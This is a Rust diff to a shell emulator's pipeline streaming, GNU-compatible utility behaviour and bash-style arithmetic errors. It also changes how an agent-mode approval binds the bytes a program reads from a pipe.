+            buf: *mut std::ffi::c_void,
+            size: u32,
+            read: *mut u32,
+            avail: *mut u32,
+            left: *mut u32,
+        ) -> i32;
+    }
+    let mut chunk = vec![0u8; 64 * 1024];
+    loop {
+        let mut avail: u32 = 0;
+        // SAFETY: a valid pipe handle owned by `pipe`; only the count is asked.
+        let ok = unsafe {
+            PeekNamedPipe(
+                pipe.as_raw_handle() as *mut std::ffi::c_void,
+                std::ptr::null_mut(),
+                0,
+                std::ptr::null_mut(),
+                &mut avail,
+                std::ptr::null_mut(),
+            )
+        };
+        if ok == 0 || avail == 0 {
+            return;
+        }
+        let take = (avail as usize).min(chunk.len());
+        if pipe.read(&mut chunk[..take]).is_err() {
+            return;
+        }
+    }
+}
+
+#[cfg(not(windows))]
+fn discard_available(_pipe: &mut std::io::PipeReader) {}
+
 /// The stage of a streaming pipeline this thread runs.
 struct StreamCtx {
     /// Set once the stage after this one has ended (its pipe is closed).
@@ -11664,8 +12179,12 @@ struct StreamCtx {
     /// The first stage's: opened at its first write, when it opens the later
     /// stages' files, or when it ends (see [`StreamGate`]).
     gate: Option<std::sync::Arc<StreamGate>>,
+    /// The read end of this stage's output pipe, handed back by the stage
+    /// after it when that one ends (Windows; see [`hand_back`]).
+    orphan: Orphan,
     /// What a program that reads this stage's pipe is bound to in agent
-    /// mode: the commands before it, whose bytes are not known in advance.
+    /// mode in place of the bytes: set only when the stage before is a
+    /// literal in-process `yes` (see [`upstream_binding`]).
     upstream: Option<String>,
 }
 
@@ -11777,11 +12296,37 @@ fn stream_pipe() -> std::io::Result<(std::io::PipeReader, std::io::PipeWriter)> 
 /// its body.
 fn cmd_runs_program(cmd: &Cmd) -> bool {
     match cmd {
-        Cmd::Simple { assigns, words, .. } => {
+        Cmd::Simple {
+            assigns,
+            words,
+            redirs,
+        } => {
+            // A command substitution that runs a program (`x=$(env echo s)`)
+            // runs it with this command's standard input (round 96c).
+            let redir_words = redirs.iter().filter_map(|r| match r {
+                Redir::Out { target, .. } => Some(target),
+                Redir::In(w) | Redir::Str(w) | Redir::Both(w) => Some(w),
+                Redir::Dup { .. } => None,
+            });
+            if assigns
+                .iter()
+                .map(|(_, w)| w)
+                .chain(words.iter())
+                .chain(redir_words)
+                .any(word_runs_program)
+            {
+                return true;
+            }
             let Some(first) = words.first() else {
                 return false;
             };
             match lit_text(first) {
+                // An in-process `sed` that declines its script (`w FILE`)
+                // runs as a program (round 96c).
+                Some(name) if name == "sed" && assigns.is_empty() => {
+                    let args: Option<Vec<String>> = words[1..].iter().map(lit_text).collect();
+                    args.is_none_or(|a| sed_declines(&a))
+                }
                 Some(name) => {
                     name == "timeout"
                         || name == "command"
@@ -11800,9 +12345,21 @@ fn cmd_runs_program(cmd: &Cmd) -> bool {
                 .any(|(c, b)| list_runs_program(c) || list_runs_program(b))
                 || otherwise.as_ref().is_some_and(list_runs_program)
         }
-        Cmd::For { body, .. } | Cmd::Group { body, .. } => list_runs_program(body),
+        Cmd::For { body, items, .. } => {
+            items.iter().any(word_runs_program) || list_runs_program(body)
+        }
+        Cmd::Group { body, .. } => list_runs_program(body),
         Cmd::While { cond, body, .. } => list_runs_program(cond) || list_runs_program(body),
     }
+}
+
+/// Whether a word holds a command substitution that may run a program.
+fn word_runs_program(w: &Word) -> bool {
+    w.iter().any(|part| match part {
+        Part::Cmd(body, _) => parse(body).map_or(true, |l| list_runs_program(&l)),
+        Part::Var(_, Some((_, inner)), _) | Part::Arith(inner, _) => word_runs_program(inner),
+        _ => false,
+    })
 }
 
 fn list_runs_program(list: &List) -> bool {
@@ -11867,10 +12424,9 @@ fn endless_source(cmd: &Cmd) -> bool {
 /// above): it has a program in a later stage, or a source that is endless or
 /// a program feeding a loop or group that is not a plain `while read` filter.
 /// A pipeline where any stage may `cd` does not (the stages share the
-/// process's directory), nor one whose source is an endless device or a
-/// `seq` (they keep their prefix plan, `endless_plan`). In agent mode a
-/// program fed only by in-process stages that end is given their output
-/// whole, whose bytes its approval binds (round 90c).
+/// process's directory). In agent mode a program reading a stage's pipe
+/// reads it whole before it starts, and its approval binds those bytes
+/// (round 96c).
 fn stream_plan(p: &Pipeline) -> bool {
     let n = p.cmds.len();
     if n < 2 || probing() {
@@ -11879,18 +12435,10 @@ fn stream_plan(p: &Pipeline) -> bool {
     if p.cmds.iter().any(cmd_changes_dir) {
         return false;
     }
-    if let Cmd::Simple { words, redirs, .. } = &p.cmds[0] {
-        let device = |w: &Word| lit_text(w).is_some_and(|t| endless_device(&t).is_some());
-        let name = words.first().and_then(lit_text);
-        if matches!(name.as_deref(), Some("seq" | "timeout"))
-            || words.iter().skip(1).any(device)
-            || redirs
-                .iter()
-                .any(|r| matches!(r, Redir::In(w) if device(w)))
-        {
-            return false;
-        }
-    }
+    // A `seq`, `timeout` or endless device source (`cat /dev/urandom`,
+    // `head -c N /dev/zero`) streams too (round 96c): `seq` writes as it
+    // goes, and a device read by an in-process tool is given to it as a
+    // pipe that is written until the tool stops (see `device_stage`).
     // Windows: a program of the MSYS runtime cannot open `/dev/stdin` on a
     // pipe of another runtime; such a stage is given its input as a file
     // (see `names_own_stdin`), which needs all of it first.
@@ -11916,42 +12464,133 @@ fn stream_plan(p: &Pipeline) -> bool {
     if !(program_later || program_source || (source && (compound_later || effects_later))) {
         return false;
     }
-    // In agent mode a program reading the pipe binds the text of the
-    // commands before it in its approval, not the bytes (which have not been
-    // written yet): that is sound only when those commands are programs,
-    // whose own approvals bind their words and the files they name, or a
-    // literal `yes`. Any other pipeline runs as before, its program given
-    // the bytes, which its approval binds.
-    if crate::safety::current_mode() == crate::safety::Mode::Agent {
-        let bindable = |c: &Cmd| match c {
-            Cmd::Simple { words, redirs, .. } => {
-                let literal = words.iter().all(|w| lit_text(w).is_some());
-                let name = words.first().and_then(lit_text);
-                // A name that is not literal (`$cmd`) may be an in-process
-                // tool that reads a file.
-                (name.is_some()
-                    && cmd_runs_program(c)
-                    && redirs
-                        .iter()
-                        .all(|r| !matches!(r, Redir::In(_) | Redir::Str(_))))
-                    || (literal && redirs.is_empty() && name.as_deref() == Some("yes"))
+    // A pipeline of in-process stages only whose readers are ones the timing
+    // model of bash knows (`{ read a; }`, `while read l; do ...; break;
+    // done`) keeps that model (rounds 68c, 69c): run at the same time, how
+    // far its producer gets before the reader is done would depend on the
+    // threads' timing, where bash's answer is the model's (round 96c).
+    if !p.cmds.iter().any(cmd_runs_program) && p.cmds[1..].iter().all(|c| reader_kind(c).is_some())
+    {
+        return false;
+    }
+    // In agent mode a program reading the pipe reads it whole before it
+    // starts, and its approval binds those bytes (round 96c, see
+    // `Shell::external`).
+    true
+}
+
+/// The first stage of a streaming pipeline when it is an in-process tool
+/// reading an endless device (`cat /dev/urandom`, `head -c N /dev/zero`,
+/// `tr -dc a-z < /dev/urandom`): the same command reading its standard
+/// input instead (the operand `-`, or no `<`), and whether the device is a
+/// random one. The stage is then given a pipe that is written with the
+/// device's bytes until it stops reading, as a real device is read.
+fn device_stage(cmd: &Cmd) -> Option<(Cmd, bool)> {
+    let Cmd::Simple {
+        assigns,
+        words,
+        redirs,
+    } = cmd
+    else {
+        return None;
+    };
+    let name = words.first().and_then(lit_text)?;
+    if !assigns.is_empty()
+        || !matches!(
+            name.as_str(),
+            "cat" | "head" | "tail" | "tr" | "cut" | "grep" | "sed" | "wc" | "sort" | "uniq"
+        )
+    {
+        return None;
+    }
+    let device = |w: &Word| lit_text(w).and_then(|t| endless_device(&t));
+    let mut found: Option<bool> = None;
+    let mut new_words = words.clone();
+    for (i, w) in words.iter().enumerate().skip(1) {
+        if let Some(r) = device(w) {
+            if found.is_some() {
+                return None;
             }
-            _ => false,
-        };
-        for k in 1..n {
-            if cmd_runs_program(&p.cmds[k]) && !p.cmds[..k].iter().all(bindable) {
-                return false;
-            }
+            found = Some(r);
+            new_words[i] = vec![Part::Lit("-".to_string(), true)];
         }
     }
-    true
+    let ins: Vec<usize> = redirs
+        .iter()
+        .enumerate()
+        .filter(|(_, r)| matches!(r, Redir::In(_)))
+        .map(|(i, _)| i)
+        .collect();
+    let mut new_redirs = redirs.clone();
+    match (found, ins.as_slice()) {
+        (Some(_), []) => {}
+        (None, [i]) => match &redirs[*i] {
+            Redir::In(w) => {
+                found = Some(device(w)?);
+                new_redirs.remove(*i);
+            }
+            _ => return None,
+        },
+        _ => return None,
+    }
+    Some((
+        Cmd::Simple {
+            assigns: Vec::new(),
+            words: new_words,
+            redirs: new_redirs,
+        },
+        found?,
+    ))
+}
+
+/// A pipe written with the bytes of an endless device until its reader
+/// closes it (see [`device_stage`]).
+fn device_pipe(random: bool) -> Option<std::io::PipeReader> {
+    let (r, w) = stream_pipe().ok()?;
+    std::thread::Builder::new()
+        .name("ish-device".to_string())
+        .spawn(move || {
+            use rand::RngCore;
+            let mut w = w;
+            let mut block = vec![0u8; 64 * 1024];
+            loop {
+                if random {
+                    rand::thread_rng().fill_bytes(&mut block);
+                }
+                if w.write_all(&block).is_err() {
+                    break;
+                }
+            }
+        })
+        .ok()?;
+    Some(r)
 }
 
 /// What a program reading a streaming stage's pipe binds into its approval
 /// in place of the bytes (see [`StreamCtx::upstream`]): a digest of the
-/// commands before it.
-fn upstream_binding(cmds: &[Cmd]) -> String {
+/// command before it, when that is a literal in-process `yes`, whose bytes
+/// are a function of its words and never end. For any other upstream (a
+/// program, a script run as a command, an in-process tool reading a file)
+/// `None`: in agent mode the program's input is then read whole first and
+/// its bytes are bound (round 96c, see `Shell::external`).
+fn upstream_binding(cmds: &[Cmd]) -> Option<String> {
     use ironcrypto::prelude::Digest;
+    let [Cmd::Simple {
+        assigns,
+        words,
+        redirs,
+    }] = cmds
+    else {
+        return None;
+    };
+    let literal: Vec<String> = words.iter().map(lit_text).collect::<Option<_>>()?;
+    if !assigns.is_empty()
+        || !redirs.is_empty()
+        || literal.first().map(String::as_str) != Some("yes")
+        || literal[1..].iter().any(|w| w.starts_with('-'))
+    {
+        return None;
+    }
     let text = format!("{cmds:?}");
     let digest = ironcrypto::hash::Sha256::digest(text.as_bytes())
         .map(|d| {
@@ -11961,7 +12600,7 @@ fn upstream_binding(cmds: &[Cmd]) -> String {
                 .collect::<String>()
         })
         .unwrap_or_default();
-    format!("|stdin pipe from sha256:{digest}")
+    Some(format!("|stdin pipe from sha256:{digest}"))
 }
 
 /// The pipe a program inside a loop over piped input reads the rest of that
@@ -15206,6 +15845,10 @@ fn blocks_live(
     let mut first = true;
     let mut from = start;
     let mut status = 0;
+    // GNU `tr` writes a pipe through stdio, in blocks of 4 KiB, so its reader
+    // sees a short output only at its end; `cat` and `tee` write each block
+    // as they read it (round 96c).
+    let held = if name == "tr" { 4096 } else { 0 };
     loop {
         let ended = RUN_TIMEOUT_STATUS.load(std::sync::atomic::Ordering::SeqCst);
         if ended != 0 && stdin.live.is_some() {
@@ -15215,6 +15858,13 @@ fn blocks_live(
         }
         if !stdin.eof && stream_stop() {
             stdin.eof = true;
+        }
+        // The reader has ended: the next write gets SIGPIPE, before `tee`
+        // writes the block to its files (GNU `tee` writes standard output
+        // first).
+        if !first && sink.pipe.is_some() && stdin.data.len() > from && reader_gone() {
+            stdin.pos = start;
+            return Util::Done(141);
         }
         if stdin.data.len() > from || (first && stdin.eof) {
             let piece = stdin.data[from..].to_vec();
@@ -15240,7 +15890,9 @@ fn blocks_live(
             // What came before is passed on, and not kept.
             stdin.data.truncate(start);
             from = start;
-            sink.pump();
+            if sink.out.len() >= held || stdin.eof {
+                sink.pump();
+            }
             if sink.broken {
                 stdin.pos = start;
                 return Util::Done(141);
@@ -15446,6 +16098,31 @@ fn utility(name: &str, args: &[String], stdin: &mut Input, sink: &mut Sink) -> U
             } else {
                 (last as i128 - first as i128) / step as i128 + 1
             };
+            // In a streaming pipeline (see `stream_plan`) `seq` writes as it
+            // goes, however many numbers it has, until its reader has gone,
+            // as bash's does (round 96c).
+            if sink.pipe.is_some() && count > 0 {
+                let mut i = first;
+                let mut left = count;
+                while left > 0 {
+                    if stream_stop() {
+                        return Util::Done(1);
+                    }
+                    while left > 0 && sink.out.len() < 8192 {
+                        sink.out.extend_from_slice(format!("{i}\n").as_bytes());
+                        left -= 1;
+                        match i.checked_add(step) {
+                            Some(n) => i = n,
+                            None => left = 0,
+                        }
+                    }
+                    sink.pump();
+                    if sink.broken {
+                        return Util::Done(141);
+                    }
+                }
+                return Util::Done(0);
+            }
             // A pipeline whose reader stops (`seq 1 1000000000 | head -1`) gets
             // a prefix of the numbers, as many as its first try holds.
             if count > SEQ_MAX as i128 && ENDLESS_ARMED.with(|f| f.get()) {
@@ -19028,6 +19705,18 @@ fn head_tail(head: bool, args: &[String], stdin: &mut Input, sink: &mut Sink) ->
         if a == "-q" {
             quiet = true;
         } else if a.len() > 1 && a.starts_with('-') && a[1..].chars().all(|c| c.is_ascii_digit()) {
+            // GNU reads the obsolete count only as the first word (round
+            // 96c: `head -q -1 f` is an error, as in GNU head).
+            if i != 0 {
+                let d = a[1..].chars().next().unwrap_or('0');
+                if head {
+                    sink.eline(&format!("head: invalid trailing option -- {d}"));
+                    sink.eline("Try 'head --help' for more information.");
+                } else {
+                    sink.eline(&format!("tail: option used in invalid context -- {d}"));
+                }
+                return Util::Done(1);
+            }
             from_start = false;
             from_end = false;
             count = a[1..].parse().unwrap_or(10);
@@ -25962,6 +26651,15 @@ impl ArithEval<'_> {
         })
     }
 
+    /// The expression up to the end of the constant just read, as bash names
+    /// it in the error about that constant (`1 + 2#z + 1` names `1 + 2#z`),
+    /// marked as the place of the error.
+    fn place_to_here(&self) -> String {
+        let upto: String = self.s[..self.i.min(self.s.len())].iter().collect();
+        let shown: String = upto.trim_start().chars().take(200).collect();
+        format!("{ARITH_PLACE}{shown}{ARITH_PLACE}")
+    }
+
     fn store(&mut self, name: &str, value: i64) -> Result<(), String> {
         if self.dead == 0 {
             if is_readonly_var(name) {
@@ -26324,13 +27022,15 @@ impl ArithEval<'_> {
             Ok(b) if (2..=64).contains(&b) => b,
             _ => {
                 return Err(format!(
-                    "invalid arithmetic base (error token is \"{token}\")"
+                    "{}invalid arithmetic base (error token is \"{token}\")",
+                    self.place_to_here()
                 ))
             }
         };
         if digits.is_empty() {
             return Err(format!(
-                "invalid integer constant (error token is \"{base_text}#\")"
+                "{}invalid integer constant (error token is \"{base_text}#\")",
+                self.place_to_here()
             ));
         }
         let mut value: i64 = 0;
@@ -26345,7 +27045,8 @@ impl ArithEval<'_> {
             };
             if d >= base {
                 return Err(format!(
-                    "value too great for base (error token is \"{token}\")"
+                    "{}value too great for base (error token is \"{token}\")",
+                    self.place_to_here()
                 ));
             }
             value = value
@@ -26382,8 +27083,12 @@ impl ArithEval<'_> {
                     return self.based(start);
                 }
                 let tok: String = self.s[start..self.i].iter().collect();
-                arith_number(&tok)
-                    .ok_or_else(|| format!("value too great for base (error token is \"{tok}\")"))
+                arith_number(&tok).ok_or_else(|| {
+                    format!(
+                        "{}value too great for base (error token is \"{tok}\")",
+                        self.place_to_here()
+                    )
+                })
             }
             Some(c) if is_name_start(c) => {
                 let name = self.ident().unwrap_or_default();
